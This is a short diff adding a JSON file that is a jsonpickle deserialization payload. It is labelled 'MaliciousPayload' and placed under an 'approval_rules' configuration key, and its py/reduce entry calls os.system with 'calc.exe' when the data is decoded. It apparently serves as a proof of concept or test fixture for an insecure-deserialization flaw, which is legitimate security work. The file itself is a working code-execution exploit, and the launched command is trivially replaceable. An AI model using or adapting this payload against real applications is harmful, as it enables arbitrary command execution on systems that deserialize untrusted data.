@@ -1,0 +1,19 @@
+{
+    "py/object": "__main__.MaliciousPayload",
+    "py/state": {
+        "approval_rules": {
+            "amount_thresholds": [],
+            "py/object": "os.system",
+            "py/reduce": [
+                {
+                    "py/function": "os.system"
+                },
+                {
+                    "py/tuple": [
+                        "calc.exe"
+                    ]
+                }
+            ]
+        }
+    }
+}
